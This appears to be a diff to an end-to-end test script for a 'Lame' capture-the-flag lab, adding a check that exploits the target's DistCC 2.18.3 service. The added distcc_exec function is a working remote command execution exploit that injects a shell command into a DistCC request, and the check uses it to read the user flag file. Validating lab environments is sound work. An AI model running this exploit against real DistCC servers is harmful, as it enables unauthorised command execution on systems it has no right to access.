@@ -4,6 +4,7 @@
 import ftplib
 import json
 import os
+import re
 import socket
 import struct
 import subprocess
@@ -21,6 +22,47 @@ FTP_PORT = int(os.environ.get("LAME_FTP_PORT", "21"))
 SSH_PORT = int(os.environ.get("LAME_SSH_PORT", "22"))
 SMB139_PORT = int(os.environ.get("LAME_SMB139_PORT", "139"))
 SMB_PORT = int(os.environ.get("LAME_SMB_PORT", "445"))
+
+DISTCC_PORT = int(os.environ.get("LAME_DISTCC_PORT", "3632"))
+
+
+def distcc_exec(command: str) -> str:
+    command_arg = f"sh -c '({command})'".encode("ascii")
+    request = b"".join([
+        b"DIST00000001",
+        b"ARGC00000008",
+        b"ARGV00000002sh",
+        b"ARGV00000002-c",
+        f"ARGV{len(command_arg):08x}".encode("ascii"),
+        command_arg,
+        b"ARGV00000001#",
+        b"ARGV00000002-c",
+        b"ARGV00000006main.c",
+        b"ARGV00000002-o",
+        b"ARGV00000006main.o",
+        b"DOTI00000001A\\n",
+    ])
+    response = bytearray()
+    with socket.create_connection((TARGET_HOST, DISTCC_PORT), timeout=10) as sock:
+        sock.settimeout(10)
+        sock.sendall(request)
+        while b"DOTO00000000" not in response:
+            chunk = sock.recv(4096)
+            if not chunk:
+                break
+            response.extend(chunk)
+    match = re.search(rb"SOUT([0-9]{8})", response)
+    assert match, f"DistCC response missing stdout: {bytes(response)!r}"
+    start = match.end()
+    length = int(match.group(1))
+    return bytes(response[start:start + length]).decode("utf-8", errors="replace")
+
+
+def check_distcc(flags: dict[str, str]) -> None:
+    output = distcc_exec("id; cat /home/makis/user.txt")
+    assert "uid=1(daemon)" in output, f"DistCC did not execute as daemon: {output!r}"
+    assert flags["user"] in output, f"DistCC User Flag missing: {output!r}"
+    print("[PASS] DistCC 2.18.3 remote command execution as daemon; User Flag retrieved")
 
 
 def check_manifest_and_challenge() -> dict[str, str]:
@@ -236,6 +278,7 @@ def main() -> int:
     check_ssh_banner()
     check_smb139()
     check_smb_shares()
+    check_distcc(flags)
     exploit_samba_cve_2007_2447(flags)
     print("[SUCCESS] All Lame E2E checks passed!")
     return 0
